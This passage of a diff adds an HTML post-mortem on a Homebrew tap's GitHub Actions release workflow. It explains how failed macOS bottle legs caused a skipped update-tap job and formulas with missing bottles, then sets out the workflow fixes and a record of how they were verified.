+publishing an Intel bottle, so the
+<code>bottle (macos-15-intel, sequoia)</code> leg began failing on every
+release with “the following formula cannot be installed from bottle and
+must be built from source”. That much was visible: fifteen red Release
+runs between 2026-09-01 and 2026-09-06.</p>
+<p>What was not visible is that the failure was never confined to Intel.
+<code>update-tap</code> declared <code>needs: [release, bottle]</code>,
+and a matrix job concludes <code>failure</code> when any leg fails —
+<code>fail-fast: false</code> lets the sibling legs finish but does not
+change the job’s aggregate result, and <code>needs</code> reads the
+aggregate. So <code>update-tap</code> was skipped on every release. By
+then <code>update-tap-url</code> had already stripped the
+<code>bottle do</code> block from the tap formula, deliberately, on the
+assumption that <code>update-tap</code> would write fresh SHAs back a
+few minutes later. With that job skipped, the assumption never held: the
+formula shipped with no bottle block at all, and
+<code>brew install preston-check</code> built from source on all four
+platforms whose bottles had in fact built successfully and been uploaded
+to the release. Verified identical across the seven releases from
+2026-09-04 to 2026-09-06 — one failed leg, <code>update-tap</code>
+skipped, every time.</p>
+<p>The lesson is that stripping state early is only safe if the step
+that restores it cannot be skipped. The strip was guarded by nothing;
+the restore was guarded by the success of five independent platform
+builds.</p>
+<p>Three changes. The Intel leg is removed from the matrix rather than
+left to fail, because no configuration of it can succeed while its
+dependencies ship no Intel bottle; Apple dropped Intel in macOS 27 and
+GitHub retires Intel runners in 2027, so Intel users now take the
+documented source-build path. <code>update-tap</code> now runs under
+<code>if: !cancelled() &amp;&amp; needs.release.result == 'success'</code>,
+publishing whichever bottles did build, so a single broken platform
+degrades that platform alone — it still waits on <code>bottle</code> via
+<code>needs</code>, it simply no longer requires every leg to have
+passed. And the zero-bottle case, which is the state that went unnoticed
+here, now emits a <code>::error::</code> annotation naming the
+consequence instead of printing “0 bottle(s)” and moving on.</p>
+<h2 id="verification-record-2026-09-06">Verification record
+(2026-09-06)</h2>
+<p>actionlint clean on release.yml. The embedded <code>update-tap</code>
+formula-rewriting script was extracted and exercised against a fixture
+tap in three cases: three of four bottles present, which produced a
+well-formed three-entry <code>bottle do</code> block inserted after the
+version line; zero bottles present, which produced the
+<code>::error::</code> annotation and no block; and a rewrite over an
+already-present block, which left exactly one <code>bottle do</code>
+block, confirming the pre-existing replace path was not disturbed.
+End-to-end confirmation requires the next release to show
+<code>update-tap</code> concluding <code>success</code> and the tap
+formula carrying four bottle SHAs.</p>
+<h2
+id="addendum-2026-09-16-the-same-platform-failure-one-tier-further-down">Addendum
+2026-09-16 — the same platform failure, one tier further down</h2>
+<p>Releases #494 to #498 failed over 2026-09-15 and 2026-09-16, and the
+watchdog reported them correctly as stateful failures it would not
+re-run. Three of the four bottle legs were green; only
+<code>bottle (macos-14, arm64_sonoma)</code> failed, with the message
+the Intel leg produced a fortnight earlier: “The following formulae
+cannot be installed from bottles and must be built from source —
+readline, bash and coreutils”. Homebrew had moved ARM macOS 11 through
+14 into support tier 3, where “CI coverage is unavailable; bottles will
+rarely be built or published”. Our own dependencies stopped having
+Sonoma bottles, and <code>brew install --build-bottle</code> refuses
+rather than building them.</p>
+<p>That leg cannot be made to pass in any useful sense. Forcing a source
+build of the dependencies would produce an <code>arm64_sonoma</code>
+bottle no one can install, because a macOS 14 user needs those same
+dependencies and Homebrew will refuse them there too. The leg is
+therefore removed, exactly as the Intel leg was, and macOS 14 and Intel
+users are pointed at <code>install.sh</code>, which is POSIX sh and
+needs no Homebrew dependencies at all. That path was already documented
+in the formula’s caveats; it is now stated wherever Homebrew is offered,
+including the landing page, which until today gave a tier 3 visitor a
+command that could only fail and no alternative.</p>
+<p>The more interesting defect is the one that let this run for five
+releases without a red <code>update-tap</code>. The 2026-09-06 guard
+asked whether <em>any</em> bottle existed. Three of four satisfied it,
+so v1.8.465 through v1.8.468 published a formula missing an entire
+platform, and every job reported success — the same silent-platform-loss
+failure as the Intel episode, in a shape the Intel fix did not cover. A
+count is not a set. <code>release.yml</code> now declares
+<code>EXPECTED_BOTTLE_TAGS</code> once at the workflow level; the matrix
+builds exactly those tags, and <code>update-tap</code> fails when any
+one of them is absent from the published formula. The failure is raised
+<em>after</em> the tap push rather than instead of it: publishing three
+bottles and going red is better for users than aborting and leaving the
+tap on <code>update-tap-url</code>’s bottle-less commit, which would
+mean source builds on every platform instead of one.</p>
+<p>Two lists that must agree will eventually disagree, so the quality
+gate now holds them together. <code>inv.bottle-tags-match-matrix</code>
+parses <code>release.yml</code> and fails if the matrix legs and
+<code>EXPECTED_BOTTLE_TAGS</code> differ in either direction, or if the
+<code>update-tap</code> guard stops reading the declaration. Adding a
+platform to the matrix without declaring it, removing one without
+undeclaring it, and orphaning the declaration were each provoked and
+each failed the gate.</p>
+<p>The tap-trust breakage behind Releases #486–#490 resolved itself
+upstream. By Release #498 every leg logged “Trusted formula
+preston-check/tap/preston-check” immediately after tapping, with no
+trust call in the workflow at all, and the runners were fetching
+homebrew/brew branches named <code>trust-bare-tap-argv</code> and
+<code>trust-normalise-tap-reference</code> in the same run. The
+<code>brew trust --tap</code> call is kept as cover in case that
+tightens again, but made non-fatal: the tap and install that follow are
+the real verdict, and an upstream change to a command we only use
+defensively must not be able to break a release.</p>
+<h2 id="verification-record-2026-09-16">Verification record
+(2026-09-16)</h2>
+<p>The <code>update-tap</code> rewriting script was extracted from the
+workflow and executed against a fixture tap in three states. All three
+expected tags present produced a three-entry <code>bottle do</code>
+block and an empty <code>missing</code> output. One tag absent produced
+a two-entry block — the tap still gains the bottles that built — plus
+the <code>::error::</code> annotation and
+<code>missing=arm64_sequoia</code>, which the post-push step turns into
+a failed job. No bottles at all produced a formula with no
+<code>bottle do</code> block and every tag listed as missing; that path
+also now strips a stale block rather than leaving a previous release’s
+SHAs attached to this release’s URL. The three invariant provocations
+described above were each observed failing, and the gate passes with
+them reverted.</p>
+</body>
+</html>
